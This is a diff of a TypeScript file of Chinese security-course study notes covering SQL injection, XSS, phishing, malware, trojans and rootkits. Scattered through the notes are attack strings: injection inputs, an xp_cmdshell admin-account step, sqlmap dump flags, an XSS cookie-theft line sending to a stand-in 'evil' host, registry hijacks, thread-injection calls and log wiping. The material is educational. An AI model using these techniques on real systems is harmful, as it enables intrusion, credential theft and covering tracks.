@@ -1,6 +1,6 @@
 import type { DetailedLecture, KnowledgePoint } from '@/types/subject';
 
-/** 第 5–9 章（m5–m9）核心考点列表（kp24–kp50） */
+/** 第 5–9 章（m5–m9）核心考点列表（kp24–kp50，保留稳定 ID 并补齐全部课件细节） */
 export const KNOWLEDGE_POINTS_PART2: KnowledgePoint[] = [
   // ==================== 第5章：Web应用安全攻防 (m5) ====================
   {
@@ -11,8 +11,8 @@ export const KNOWLEDGE_POINTS_PART2: KnowledgePoint[] = [
     summary:
       '现代 Web 采用浏览器/服务器（B/S）与 MVC 三层解耦架构，其安全威胁贯穿网络层、系统层、Web 服务软件层、Web 应用层及数据层。',
     details: [
-      '架构与协议：表示层（HTML/CSS/JS）→ 业务逻辑层（ASP/PHP/JSP/Java）→ 数据访问层（MySQL/MS SQL Server 等）；HTTP（TCP 80，无状态明文传输）vs HTTPS（TCP 443，基于 SSL/TLS 加密认证）。',
-      '五层 Web 攻击路线：信息收集（手工审查/站点镜像/Google Hacking）→ 漏洞探测 → 攻击 Web 服务器软件（如早期 IIS `+.htr`、`::$DATA` 解析漏洞）→ 攻击 Web 应用程序（代码注入/SQL 注入/XSS）→ 攻击 Web 数据内容（窃密/篡改/挂马）。',
+      '架构与协议：表示层（HTML/CSS/JS）→ 业务逻辑层（ASP/PHP/JSP/Java 等）→ 数据访问层（MySQL/MS SQL Server 等）；HTTP（TCP 80，无状态明文传输）vs HTTPS（TCP 443，基于 SSL/TLS 加密认证）。',
+      '五层 Web 攻击路线：信息收集（手工审查/站点镜像/Google Hacking）→ 漏洞探测 → 攻击 Web 服务器软件（如早期 IIS `+.htr`、`::$DATA` 源码泄露）→ 攻击 Web 应用程序（SQLi/XSS/CSRF/文件上传/命令注入）→ 攻击 Web 数据内容（窃密/篡改/挂马）。',
       '各层核心威胁对照：网络层面临窃听与身份假冒；系统层面临远程/本地渗透；服务层面临 Web 服务器漏洞；应用层面临注入与 XSS；数据层面临敏感泄露与内容篡改。',
     ],
     examTip:
@@ -22,13 +22,13 @@ export const KNOWLEDGE_POINTS_PART2: KnowledgePoint[] = [
     id: 'kp25',
     module: 'm5',
     level: '分析',
-    title: '代码注入原理与 SQL 注入成因、危害及典型语句分析',
+    title: '代码注入原理与 SQL 注入成因、五类 Payload 及典型语句分析',
     summary:
-      '代码注入源于输入验证不完善，导致用户输入被后台当作可执行指令运行；SQL 注入专攻数据访问层，是危害最广的 Web 应用漏洞之一。',
+      '代码注入源于输入验证不完善，导致用户输入被后台当作可执行指令运行；SQL 注入专攻数据访问层，按回显方式分为联合、布尔盲注、时间盲注、报错与堆叠五类。',
     details: [
       '代码注入家族：包含 SQL 注入、PHP/ASP 注入（植入 Webshell）、Shell 命令注入以及 LDAP/XPath/XML/SSI 注入。',
-      'SQL 注入成因：未过滤或转义特殊字符（单引号、反引号、双下划线、分号、百分号等），或未严格检查参数数据类型，导致动态拼接时恶意输入破坏原 SQL 语法结构。',
-      '典型注入语句剖析：① 认证绕过：输入 `huangrong\' OR \'1\'=\'1` 拼接出 `WHERE username =\'huangrong\' OR \'1\'=\'1\' AND ...` 使条件恒真绕过登录；② 堆叠删表：整型参数未检类型时，`WHERE id = 1; DROP TABLE accounts;` 直接删除数据表。',
+      'SQL 注入成因：未过滤或转义特殊字符（单引号、反引号、分号、`%` 等），或未严格检查参数数据类型，导致动态拼接破坏原 SQL 语法树。',
+      '课件典型语句：① 认证绕过：输入 `huangrong\' OR \'1\'=\'1` 使条件恒真；② 堆叠删表：整型参数未检类型时 `WHERE id = 1; DROP TABLE accounts;` 直接删表；③ 五类注入扩展：联合查询（`UNION SELECT`）、布尔盲注、时间盲注（`SLEEP`/`WAITFOR DELAY`）、报错注入（`extractvalue`）与堆叠注入。',
       '五大危害：窃取敏感数据/拖库、绕过身份认证、篡改或删库、上传 Webshell 后门、借助数据库扩展存储过程本地提权控制整台服务器。',
     ],
     examTip:
@@ -38,13 +38,13 @@ export const KNOWLEDGE_POINTS_PART2: KnowledgePoint[] = [
     id: 'kp26',
     module: 'm5',
     level: '应用',
-    title: 'SQL 注入五步实战流程、自动化工具与综合防御体系',
+    title: 'SQL 注入五步实战流程、自动化工具与 JDBC 预编译防御代码',
     summary:
       '完整 SQL 注入遵循“发现注入点 → 判库 → 二分法猜解口令 → 上传后门/拖库 → 提权与扩展存储过程”五步链条，根治方案在于参数化预编译与代码数据分离。',
     details: [
-      '五步攻击流程：① **发现注入点**：整型用单引号报错、`and 1=1` 正常、`and 1=2` 异常；字符型用单引号、`\' and \'1\'=\'1` 与 `\' and \'1\'=\'2`；② **判断数据库类型**：利用系统变量（如 MS SQL Server 的 `user`/$$\\texttt{db\\_name()}$$、MySQL 的 `basedir`）或系统表（ACCESS `msysobjects`、SQL Server `sysobjects`、MySQL `mysql`）；③ **二分法猜解口令**：先猜表名与列名，再用 `len()` 猜长度、用 `asc(mid())` 逐位二分逼近 ASCII 码；④ **上传后门/拖库**：借后台上传或 SQL Server `bcp` 命令导出 ASP 后门；⑤ **本地提权**：利用 `sa` 权限调用扩展存储过程 $$\\texttt{xp\\_cmdshell}$$ 执行 `net user /add` 添加管理员账户。',
-      '自动化工具：主流工具 **SQLMap**（如 `sqlmap -u "..." --data="..." --dump`），以及 Pangolin、阿D、NBSI、HDSI、SPIKE Proxy。',
-      '防御体系（“限制、拒绝、净化”）：核心是使用**参数化查询 / 预编译 SQL / 存储过程**与类型安全参数编码；严格输入验证（如 URLScan、PHP $$\\texttt{filter\\_input()}$$ / $$\\texttt{filter\\_var()}$$）；数据库账号遵循**最小权限原则**（严禁 Web 直接用 `sa`/`root` 连接）；禁止明文存口令；关闭详细 SQL 错误回显。',
+      '五步攻击流程：① **发现注入点**（整型 `\'` / `and 1=1` / `and 1=2`；字符型 `\'` / `\' and \'1\'=\'1` / `\' and \'1\'=\'2`）；② **判断数据库类型**（系统变量 `db_name()`/`user`/`basedir` 或系统表 ACCESS `msysobjects`、SQL Server `sysobjects`、MySQL `mysql`）；③ **二分法猜解口令**（表名→列名→`len()`→`asc(mid())`）；④ **上传后门/拖库**（如 SQL Server `bcp` 导 ASP 后门）；⑤ **本地提权**（`sa` 权限调 `xp_cmdshell` 加管理员用户）。',
+      '自动化工具：主流工具 **SQLMap**（`--dbs` / `--tables` / `--dump`），以及 Pangolin、阿D、NBSI、HDSI、SPIKE Proxy。',
+      '防御体系（“限制、拒绝、净化”）：核心是**参数化查询 / 预编译 SQL（如 Java JDBC `PreparedStatement`、PHP PDO）/ 存储过程**；严格输入验证（URLScan、PHP `filter_input()`/`filter_var()`）；数据库**最小权限原则**；禁明文存口令；关闭详细错误回显。',
     ],
     examTip:
       '必考辨析：ACCESS 系统表为 `msysobjects`，MS SQL Server 为 `sysobjects`，MySQL 为 `mysql`；防御 SQL 注入最根本的技术手段是参数化查询/预编译 SQL！',
@@ -53,14 +53,14 @@ export const KNOWLEDGE_POINTS_PART2: KnowledgePoint[] = [
     id: 'kp27',
     module: 'm5',
     level: '辨析',
-    title: '跨站脚本攻击（XSS）原理、与代码注入对比及三种类型',
+    title: '跨站脚本攻击（XSS）原理、与代码注入对比及三种类型 PoC',
     summary:
       'XSS 与代码注入拥有相同的“输入未净化”漏洞根源，但代码注入攻击 Web 服务器本身，而 XSS 借受信任网站向其他浏览器访问者投递并执行恶意客户端脚本。',
     details: [
-      'XSS vs 代码注入：相同点在于 Web 应用均未对非预期输入做全面校验与净化；**核心差异在最终攻击目标**——代码注入攻陷 Web 服务器/数据库，XSS 攻击的是浏览该站点的**其他普通用户浏览器**（脚本类型为 JavaScript、Flash ActionScript 等）。',
-      '持久性（存储型）XSS：恶意脚本被 Web 应用持久化写入后台数据库（如论坛帖子、留言板、博客），此后所有浏览该页面的用户都会自动触发执行，波及面最广、危害最大。',
-      '非持久性（反射型）XSS：恶意脚本嵌在 URL 参数中，后台直接将其反射回响应页面，不落库，通常需要结合社会工程学/邮件诱骗受害者点击特制链接触发。',
-      'DOM-based XSS（本地型）：不依赖服务端把脚本拼入 HTML，而是前端 JavaScript 直接读取不可信输入（如 URL 片段）并在浏览器本地动态修改 DOM 树触发脚本执行。',
+      'XSS vs 代码注入：相同点在于 Web 应用均未对非预期输入做全面校验与净化；**核心差异在最终攻击目标**——代码注入攻陷 Web 服务器/数据库，XSS 攻击的是浏览该站点的**其他普通用户浏览器**。',
+      '持久性（存储型）XSS：恶意脚本持久化写入后台数据库（论坛帖子、留言板、博客），所有浏览该页面的用户均自动中招，波及面最广、危害最大。',
+      '非持久性（反射型）XSS：恶意脚本嵌在 URL 参数中，后台原样反射回响应页面，不落库，常结合社工邮件诱骗点击触发。',
+      'DOM-based XSS（本地型）：不依赖服务端把脚本拼入 HTML，而是前端 JS 直接读取 `location.hash`/`search` 等不可信源并经 `innerHTML`/`document.write` 写入 DOM 触发。',
     ],
     examTip:
       '高频简答：准确说出 XSS 与 SQL 注入的“同源异靶”关系，以及存储型、反射型、DOM 型三类 XSS 在数据落库与触发路径上的核心区别！',
@@ -69,16 +69,16 @@ export const KNOWLEDGE_POINTS_PART2: KnowledgePoint[] = [
     id: 'kp28',
     module: 'm5',
     level: '应用',
-    title: 'XSS 典型攻击载荷（Cookie 窃取/会话劫持/挂马/蠕虫）与前后端防护',
+    title: 'XSS 典型载荷（Cookie 窃取/挂马/AJAX 蠕虫）与 CSP/HttpOnly 防护',
     summary:
       '一旦恶意 JavaScript 在受害者浏览器同源上下文中运行，即可窃取会话 Cookie、冒充用户操作、隐蔽挂马甚至借 AJAX 实现自我复制式 XSS 蠕虫爆发。',
     details: [
-      '四大典型攻击载荷：① **窃取 Cookie 与会话劫持**（`<script>document.location="http://evil/get.php?c="+document.cookie;</script>` 或借 `<img>` 请求外带 `document.cookie` 中的 `sid`）；② **假冒身份操作**（利用窃得的 `sid` 伪造 HTTP POST 请求发帖/改密）；③ **网页挂马**（注入零宽高 `<iframe src="..." height=0 width=0>` 静默加载木马页）；④ **XSS 蠕虫**（利用 `XMLHttpRequest` / AJAX 携带当前用户 Cookie 自动发布含自身脚本的新帖，实现裂变传播）。',
-      '服务端防御（“限制、拒绝、净化”）：严格校验过滤用户输入；**输出净化编码（如 `HTMLEncode()` 将 `<`、`>`、`"`、`\'` 转义为 HTML 实体）**；消除危险输入点。',
-      '客户端防御：为敏感会话 Cookie 设置 **`HttpOnly`** 属性（禁止前端 `document.cookie` 脚本读取，有效阻断 Cookie 窃取）；提高浏览器安全等级并养成安全浏览习惯。',
+      '四大典型载荷：① **窃取 Cookie 与会话劫持**（`document.cookie` 经 `location` 或 `<img>` 外带）；② **假冒身份操作**（利用窃得的 `sid` 伪造 HTTP POST 请求发帖/改密）；③ **网页挂马**（零宽高 `<iframe height=0 width=0>` 静默加载网马页）；④ **XSS 蠕虫**（`XMLHttpRequest` / AJAX 携带当前用户 Cookie 自动发布含自身脚本的新帖裂变传播）。',
+      '服务端防御（“限制、拒绝、净化”）：严格输入白名单验证 + **输出净化编码（`HTMLEncode()`）** + 下发 **CSP（Content-Security-Policy）** 响应头限制外源脚本执行。',
+      '客户端/会话防御：敏感会话 Cookie 强制设置 **`HttpOnly`**（禁 JS 读 `document.cookie`）+ `Secure` + `SameSite`（同时配合防御 CSRF，见 `kp54`）。',
     ],
     examTip:
-      '牢记防御 XSS 的两个核心关键词：服务端**输出编码 `HTMLEncode()`**，Cookie 层开启 **`HttpOnly`**（防止 JS 窃取会话令牌）！',
+      '牢记防御 XSS 的核心组合：服务端**输出编码 `HTMLEncode()`** + **CSP**，Cookie 层开启 **`HttpOnly`**（防止 JS 读取会话令牌）！',
   },
   {
     id: 'kp29',
@@ -88,9 +88,9 @@ export const KNOWLEDGE_POINTS_PART2: KnowledgePoint[] = [
     summary:
       '浏览器端安全威胁集中表现为高度伪装的钓鱼站点与利用客户端漏洞静默植入的网页木马（Drive-by Download），需要技术认证与用户警觉协同应对。',
     details: [
-      '钓鱼攻击流程与欺骗技巧：架设高仿网站 + 借垃圾邮件、DNS 中毒或 Pharming 重定向引流；常见伪装技巧包括用 IP 替代域名、形似域名（`1enovo.com` 冒充 `lenovo.com`、`shoufan.com` 冒充 `shoufang.com.cn`）、**IDN 同形异义 URL（基于 RFC 3492 Punycode 利用西里尔字母等视觉相同字符伪造域名）**、URL 编码混淆、以及篡改受害者本地 `hosts` 文件。',
-      '身份认证安全强度排序与钓鱼防范：**硬件 U 盾 > 软件证书 > 纯静态口令**；防范需核对真实域名、关键网站手动键入书签访问、开启浏览器反钓鱼识别并及时修补漏洞。',
-      '网页木马（Drive-by Download，网马）：利用浏览器或插件漏洞（如历史经典 MS06-014、MS07-017 ANI 动画光标漏洞），通过多层隐藏 `<iframe>`/`<script>` 跳转感染链静默下载执行木马。防范核心为自动更新系统与浏览器补丁、采用带沙箱隔离机制的现代浏览器并开启杀软实时防护。',
+      '钓鱼五类欺骗技巧：IP 代替域名、形似域名（`1enovo.com` vs `lenovo.com`、`shoufan.com` vs `shoufang.com.cn`）、**IDN 同形异义 URL（RFC 3492 Punycode `xn--`）**、URL 编码混淆、以及篡改受害者本地 `hosts` 文件。',
+      '身份认证安全强度排序与钓鱼防范：**硬件 U 盾 > 软件证书 > 纯静态口令**；核对真实域名、关键网站手动键入书签访问、开启浏览器反钓鱼识别并及时修补漏洞。',
+      '网页木马（Drive-by Download，网马）：利用浏览器或插件漏洞（如 MS06-014、MS07-017 ANI 动画光标漏洞），通过多层隐藏 `<iframe>`/`<script>` 跳转感染链静默下载执行木马。防范核心为自动更新补丁、多进程沙箱浏览器与杀软实时监控。',
     ],
     examTip:
       '记住认证方式安全性排序（硬件 U 盾 > 软证书 > 口令）及 IDN 同形异义 URL（Punycode，RFC 3492）的视觉欺骗原理！',
@@ -105,11 +105,11 @@ export const KNOWLEDGE_POINTS_PART2: KnowledgePoint[] = [
     summary:
       '恶意代码（Malware）是未经授权带来危害结果的程序总称，不同类别在“是否依赖宿主文件、是否主动繁殖传播、核心危害意图”上存在清晰界限。',
     details: [
-      '计算机病毒（Virus）：核心特征是**自我复制并感染其他宿主文件**（四种感染方式：前附着、插入、覆盖、后附着）；典型案例：CIH（改写 MBR 与 BIOS）、Melissa（Word 宏邮件病毒）、熊猫烧香（感染 PE 可执行文件）。',
-      '计算机蠕虫（Worm）：**无需依附宿主文件，可独立运行并主动利用网络/漏洞/邮件/P2P 自动传播副本**；典型案例：Code Red（利用 IIS 漏洞）、SQL Slammer（SQL Server 溢出）、ILOVEYOU（VBS 邮件蠕虫）。',
-      '特洛伊木马（Trojan）：**一般不自我繁殖**，伪装成正常软件诱骗运行，暗中窃密或开放后门供远程控制（代表：冰河、SubSeven、灰鸽子）。',
-      '间谍软件（Spyware）与灰色软件：未经许可采集键盘记录、Cookie、屏幕等隐私外传；分明确有害的恶意间谍软件（默认查杀）与正邪难辨、常源自合法厂商的灰色软件（默认关闭需手动查杀）。',
-      '逻辑炸弹与 Rootkit/Bootkit：逻辑炸弹在满足特定日期/条件时触发破坏；Rootkit/Bootkit 则专注隐藏恶意文件、进程与连接，维持长期潜伏控制。',
+      '计算机病毒（Virus）：**自我复制并感染其他宿主文件**（前附着、插入、覆盖、后附着）；典型案例：CIH（改写 MBR/BIOS）、Melissa（Word 宏邮件病毒）、熊猫烧香（感染 PE）。',
+      '计算机蠕虫（Worm）：**无需依附宿主，独立运行并主动利用网络/漏洞/邮件/P2P 传播副本**；典型案例：Code Red（IIS）、SQL Slammer（SQL Server 溢出，`0x42B0C9DC` `jmp esp`）、ILOVEYOU（`.TXT.vbs` 邮件蠕虫）。',
+      '特洛伊木马（Trojan）：**一般不自我繁殖**，伪装正常软件诱骗运行，开放后门远控或窃密（冰河、SubSeven、灰鸽子、NetBull、广外女生）。',
+      '间谍软件（Spyware）与灰色软件：采集按键/Cookie/屏幕外传；分恶意间谍软件（特征库 `LPT$VPN.xxx`，默认查杀）与合法厂商灰色软件（特征库 `TMAPTN.PTN`，默认关闭）。',
+      '逻辑炸弹与 Rootkit/Bootkit：逻辑炸弹按条件触发破坏；Rootkit/Bootkit 专注隐藏痕迹长期潜伏。趋势：地域定向化、逼近零日攻击、多形态融合。',
     ],
     examTip:
       '最常考的三者区分：病毒=寄生宿主+感染文件；蠕虫=独立体+网络主动繁殖；木马=伪装诱骗+远程控密且不主动繁殖。',
@@ -118,13 +118,13 @@ export const KNOWLEDGE_POINTS_PART2: KnowledgePoint[] = [
     id: 'kp31',
     module: 'm6',
     level: '理解',
-    title: '恶意代码常见传播途径与五大隐性行为',
+    title: '恶意代码攻击模型、常见传播途径与五大隐性行为',
     summary:
       '恶意代码侵入系统通常经历“传播进入 → 修改设置自启动 → 激活破坏/隐性载荷”三步，辨识强传播渠道与五大隐性行为是防御与应急响应的基础。',
     details: [
-      '五大强传播途径：① **电子邮件**（HTML 脚本或伪装压缩包附件，利用通讯录扩散）；② **网络共享**（扫描 `ADMIN$`/`IPC$`/`C$` 默认共享配合弱口令爆破感染）；③ **P2P/网盘共享**（伪装热门游戏/注册机诱骗下载）；④ **系统及软件漏洞**（如 RPC-DCOM MS03-026、WebDAV MS03-007、LSASS MS04-011 振荡波、SMB MS17-010）；⑤ **移动磁盘传播**。',
-      '弱传播（非繁殖型）进入途径：网页挂马感染、与正常软件捆绑安装、用户直接误运行、由其他木马/下载器下载释放（多数木马与间谍软件走此通道）。',
-      '恶意代码五大隐性行为：① **下载与后门（Downloader & Backdoor）**；② **信息收集（Stealer，窃取网银/聊天/游戏凭据并经 SMTP 外发）**；③ **文件感染（Infector）**；④ **网络攻击（Attacker，如发动漏洞扫描、DDoS 或局域网 ARP 欺骗）**；⑤ **自身隐藏（Hide & Rootkit，设隐藏/系统/只读属性或加载 `.SYS` 驱动隐藏）**。',
+      '五大强传播途径：① **电子邮件**（HTML 脚本或附件借通讯录扩散）；② **网络共享**（扫描 `ADMIN$`/`IPC$`/`C$` 默认共享 + 弱口令）；③ **P2P/网盘共享**（伪装游戏/注册机）；④ **系统及软件漏洞**（MS03-026 RPC-DCOM、MS03-007 WebDAV、MS04-011 LSASS 振荡波、MS17-010）；⑤ **移动磁盘传播**。',
+      '弱传播（非繁殖型）进入途径：网页挂马、软件捆绑、用户直接误运行、由下载器（Downloader）释放。注意：除引导区病毒外，均须获得执行机会才能生效。',
+      '恶意代码五大隐性行为：① **下载与后门（Downloader & Backdoor）**；② **信息收集（Stealer，SMTP 外发账密）**；③ **文件感染（Infector）**；④ **网络攻击（Attacker，漏洞扫描/DDoS/ARP 欺骗）**；⑤ **自身隐藏（Hide & Rootkit，设隐藏/系统/只读属性或加载 `.SYS` 驱动）**。',
     ],
     examTip:
       '注意课件强调：除引导区病毒外，其他恶意代码都必须在系统中获得执行机会才能生效；需区分“强传播途径”与木马常用的“非传播进入途径”。',
@@ -133,49 +133,48 @@ export const KNOWLEDGE_POINTS_PART2: KnowledgePoint[] = [
     id: 'kp32',
     module: 'm6',
     level: '熟记',
-    title: '恶意代码自启动机制与系统加载形态',
+    title: '恶意代码自启动机制、隐蔽注册表全项与路径优先级劫持',
     summary:
-      '为在系统重启后持久驻留，绝大多数恶意代码（引导区病毒除外）会通过篡改注册表、配置文件、批处理或启动目录实现开机自启，并以多种形态寄宿。',
+      '为在系统重启后持久驻留，恶意代码广泛篡改注册表启动项、文件关联、Winlogon、AppInit、BHO、系统服务、屏保及配置文件，并以进程/DLL/驱动三种形态寄宿。',
     details: [
-      '① **修改注册表（最核心）**：启动项 `HKLM/HKCU\\Software\\Microsoft\\Windows\\CurrentVersion` 下的 `Run`、`RunOnce`、`RunServices`、`RunServicesOnce`；文件关联劫持（修改 `HKCR\\exefile\\shell\\open\\command` 为 `virus.exe %1 %*`，打开任意 exe 均先启动病毒）；注册为系统服务；挂载浏览器辅助对象 **BHO**。',
-      '② **修改系统配置文件**：`wininit.ini` 的 `[Rename]` 节、`win.ini` 的 `[windows]` 节（`load=`/`run=`）、`system.ini` 的 `[boot]` 节（`Shell = Explorer.exe virus.exe`）。',
-      '③ **修改批处理与启动文件夹**：向 `winstart.bat`、`autoexec.bat` 追加指令；或向当前用户 `StartUp` / 公共 `Common StartUp` 目录投放快捷方式或改写其注册表路径。',
-      '④ **三种运行加载形态**：独立进程或系统服务（`.EXE`）、注入正常系统进程的动态链接库（`.DLL`/`.OCX`）、以及深入内核环的驱动程序（`.SYS`）。',
+      '① **注册表核心启动位置**：`Run`/`RunOnce`/`RunServices`/`RunOnceEx`；文件关联劫持（`HKCR\\exefile\\shell\\open\\command`、`txtfile`）；系统服务（`HKLM\\SYSTEM\\CurrentControlSet\\Services`）；`Winlogon`（`Shell`/`Userinit`/`Notify`）；$$\\texttt{AppInit\\_DLLs}$$；**BHO** 浏览器辅助对象；屏幕保护程序（`.scr` / `SCRNSAVE.EXE`）。',
+      '② **配置文件、批处理与启动文件夹**：`wininit.ini`（`[Rename]`）、`win.ini`（`[windows]` 的 `load=`/`run=`）、`system.ini`（`[boot]` 的 `Shell=`）；`winstart.bat`/`autoexec.bat`；用户 `StartUp` 与公共 `Common StartUp`。',
+      '③ **路径优先级劫持**：利用系统搜索顺序放置同名恶意可执行文件或 DLL（如 Code Red 在 `C:\\`、`D:\\` 放置仿冒 `EXPLORER.EXE`）。',
+      '④ **三大运行加载形态**：独立进程/服务（`.EXE`）、注入白进程的动态库（`.DLL`/`.OCX`）、内核驱动（`.SYS`）。',
     ],
     examTip:
-      '应急排查主机自启动必查四处：注册表 Run/服务/文件关联、启动目录、系统配置/批处理、以及异常 `.DLL`/`.SYS` 模块。',
+      '应急排查主机自启动必查注册表 Run/文件关联/服务/Winlogon/AppInit/BHO、启动目录、系统 ini/批处理及异常 `.DLL`/`.SYS` 模块。',
   },
   {
     id: 'kp33',
     module: 'm6',
     level: '分析',
-    title: '特洛伊木马的工作方式、植入伪装、连接建立与防范',
+    title: '特洛伊木马的工作方式（Mini 木马）、植入保活与五大连接技术',
     summary:
-      '特洛伊木马以“隐蔽潜伏、非授权远程控制”为核心特征，在植入伪装与穿透防火墙回连机制上不断演进，是渗透后维持访问权限的主力工具。',
+      '特洛伊木马以“隐蔽潜伏、非授权远程控制”为核心特征，历经五代演进，在植入伪装与穿透防火墙回连机制上不断升级，是维持访问权限的主力工具。',
     details: [
-      '定义、特点与工作方式：非法驻留目标并按预设或远程指令窃密/控机；三大特点为**隐蔽性强、潜伏/保活能力强、非授权性**；一般采用 **C/S（控制端-服务端）模式**（“口令邮差”类直接将密码发回邮箱，可无需控制端）。',
-      '伪装与植入技术：伪装成图片/游戏文档、与合法安装程序捆绑、**白加黑**（利用合法带签名白程序加载同目录恶意黑 DLL）、拷贝至 `system32` 使用高仿系统文件名（如数字 0 冒充字母 o：`Svch0st.exe` 伪装 `Svchost.exe`）、以及双进程相互守护保活（如经典“冰河”木马）。',
-      '五大连接建立技术：① 主动监听固定端口（易被防火墙拦）；② **反弹端口型木马**（服务端主动向外连控制端，巧妙穿透 NAT 与只防入站的防火墙）；③ **合并端口木马**（复用 80/443 等已有合法服务端口）；④ **ICMP 协议通信**（不开放任何 TCP/UDP 端口，把指令藏在 ICMP 报文载荷中）；⑤ 原始套接字嗅探型（仅监听特定激活暗号包才唤醒）。',
-      '综合防范：定期排查注册表自启动项与 `system32` 高仿系统名文件；检查异常外连与反弹端口；配置出站防火墙策略阻断非法回连；利用杀软与内存检测工具排查线程注入与异常 DLL；拒绝运行陌生邮件附件与来源不明捆绑包。',
+      '工作方式与特点：非法驻留窃密/远控，三大特点为**隐蔽性强、潜伏/保活能力强、非授权性**；一般为 **C/S 模式**（“口令邮差”无需客户端）；对比远程管理软件差异在于“隐蔽性与非授权性”。',
+      '植入伪装与保活：伪装图片/游戏、程序捆绑、**白加黑**、`system32` 高仿系统名（`Svch0st.exe` vs `Svchost.exe`、`Kernel16.DLL` vs `Kernel32.DLL`、`Spo0lsv.exe`），以及**冰河双进程相互守护**（`Kernel32.exe` 与劫持 `.txt` 关联的 `Sysexplr.exe` 互检修复）。',
+      '五大连接建立技术：① 正向监听端口（Mini 木马 TCP Socket）；② **全反弹/半反弹端口型**（服务端主动连控制端 TCP 80/443 穿透 NAT；半反弹借肉鸡中转指令）；③ **合并端口木马**（替换 DLL 复用已有服务端口）；④ **ICMP 协议通信**（无端口，指令藏 ICMP 载荷）；⑤ **原始套接字嗅探型**（仅监听特定暗号包唤醒）。',
     ],
     examTip:
-      '高频考点：反弹端口型木马由受害机“主动向外连接”控制端，因此能有效穿透 NAT 与默认放行出站流量的防火墙！',
+      '高频考点：全反弹端口型木马由受害机“主动向外连接”控制端穿透 NAT/入站防火墙，但会暴露控制者 IP；半反弹借肉鸡中转命令但回传阶段仍需关注 IP 隐藏！',
   },
   {
     id: 'kp34',
     module: 'm6',
     level: '分析',
-    title: 'Rootkit 三层分类、Hook 隐藏技术与恶意代码处理流程',
+    title: 'Rootkit 三层分类、Hook 链隐藏伪代码与远程线程注入',
     summary:
-      'Rootkit 通过替换系统工具或深度钩挂内核函数（Hook）向管理员隐瞒自身文件、进程、网络连接与驱动模块；恶意代码处理则强调动静结合与纵深防御。',
+      'Rootkit 通过替换系统工具或深度钩挂内核函数（Hook）向管理员隐瞒文件、进程、连接与驱动模块，Windows 木马亦常用远程线程注入实现无独立进程隐藏。',
     details: [
-      'Rootkit 三层分类：① **应用级**：替换 `login`、`ps`、`ls`、`netstat` 等系统命令或改写配置；② **内核级**：在 Linux 下分 **LKM Rootkit**（加载内核模块并 Hook 系统调用）与 **非 LKM Rootkit**（直接读写 `/dev/mem`、`/dev/kmem` 修改内核内存）；③ **硬件级（BIOS Rootkit / Bootkit）**：在操作系统启动前夺取控制权或借虚拟化层托管整个 OS。',
-      'Hook（钩子）本质与分类：本质相当于函数调用链上的“**中间人**”，拦截参数与返回值。分为三类：① **代码修改型**：Inline-Hook（直接修改内存中目标函数入口指令跳转）；② **表修改型**：导入表/导出表 Hook、虚表 Hook、Windows 系统调用表 **SSDT Hook**、中断描述符表 **IDT Hook**（借 `sidt` 获取表址修改如 `int 0x80` / `int 0x1` 处理入口）；③ **其他机制**：基于异常处理与调试寄存器 DR 断点。',
-      'Linux 内核隐藏目标对照：隐藏文件 Hook $$\\texttt{sys\\_getdents64}$$；隐藏进程隐藏 `/proc` 进程目录；隐藏网络连接 Hook $$\\texttt{sys\\_read}$$ 或修改 $$\\texttt{tcp4\\_seq\\_show}$$；隐藏模块 Hook 查模块调用或直接从**内核模块链表摘除**。Windows 下木马亦常用远程线程注入与挂接 PSAPI 隐藏自身。',
-      '恶意代码处理技术：检测涵盖特征码扫描、启发式分析与 API Hook 行为监测；收集依靠蜜罐捕获；分析坚持**静态反汇编 + 动态沙箱监控相结合**；处置落实及时打补丁、关默认共享、启杀软与防火墙。',
+      'Rootkit 三层分类：① **应用级**（替换 `login`/`ps`/`ls`/`netstat`）；② **内核级**（Linux 分 **LKM Rootkit** 与直接改写 `/dev/mem`、`/dev/kmem` 的 **非 LKM Rootkit**）；③ **硬件级（BIOS Bootkit）**。',
+      'Hook 本质与分类：本质是调用链上的“**中间人**”。分代码修改型（**Inline-Hook**）、表修改型（导入/导出/虚表、**SSDT Hook**、**IDT Hook** `sidt` 修改表项地址）与其他（异常处理/`DR` 调试寄存器 `int 0x1`）。',
+      'Linux 内核隐藏接口：`sys_getdents64`（隐藏文件）、`/proc`（隐藏进程）、`sys_read`/`tcp4_seq_show`（隐藏连接）、`sys_query_module`/`list_del` 链表摘除（隐藏模块）、`sys_ioctl` `SIOCGIFFLAGS`（隐藏混杂模式）；日志擦除涉及 `/var/log/messages`、`lastlog`、`utmp`、`wtmp` 与 `HISTFILE=/dev/null`。',
+      'Windows 进程隐藏：远程线程注入（`OpenProcess` → `VirtualAllocEx` → `WriteProcessMemory` → `CreateRemoteThread`）与挂接 PSAPI；恶意代码查杀与灰鸽子排查流程详见 `kp55`。',
     ],
     examTip:
-      '常考 Hook 本质（调用路径上的中间人）与三类核心方法：Inline Hook（改函数代码）、SSDT Hook（改系统调用表）、IDT Hook（改中断向量表）。',
+      '区分表修改 IDT Hook（改表项中处理函数地址）与 Inline-Hook（顺表项改函数入口指令代码），牢记 `sys_getdents64` 隐藏文件与 `list_del` 摘链！',
   },
 
   // ==================== 第7章：口令攻击与认证防护 (m7) ====================
@@ -187,9 +186,9 @@ export const KNOWLEDGE_POINTS_PART2: KnowledgePoint[] = [
     summary:
       '身份认证只允许合法授权主体访问资源，口令被称为网络安全的“头等大事、最后底线”；口令安全的技术核心在于通过长度与字符集显著提高穷举时间代价。',
     details: [
-      '4W 身份认证体系：① **What do you know**（所知：口令/密码）；② **What do you have**（所持：智能卡/硬件令牌/身份证/学生证）；③ **Who you are**（所具：指纹/虹膜等生物特征）；④ **Where you are**（所在：地理位置/校内 IP 范围认证）。',
-      '口令的核心地位：被称为网络安全的“The first thing and the last thing”（头等大事、最后底线）。',
-      '口令空间量化计算（课件原例）：不考虑时间因素，任何口令皆可暴力穷举，安全关键是指数级拉高时间成本。若字符集大小为 $$C$$、口令长度为 $$L$$，总组合数为 $$C^L$$。仅 7 位纯数字口令空间为 $$10^7$$；若混用数字（10）+ 小写（26）+ 大写（26）+ 特殊符号（32）共 94 种字符，7 位口令空间跃升至 $$(10+26+26+32)^7 = 94^7 \\approx 6.48 \\times 10^{13}$$（课件近似记 $$6 \\times 10^{13}$$），破解难度暴增六百多万倍！',
+      '4W 身份认证体系：① **What do you know**（所知：口令）；② **What do you have**（所持：智能卡/微信/学生证/身份证）；③ **Who you are**（所具：指纹/虹膜）；④ **Where you are**（所在：各地消费券/校内 IP 范围）。',
+      '口令搜索空间公式：若字符集大小为 $$C$$、口令长度为 $$L$$，则穷举组合数为 $$N = C^L$$。',
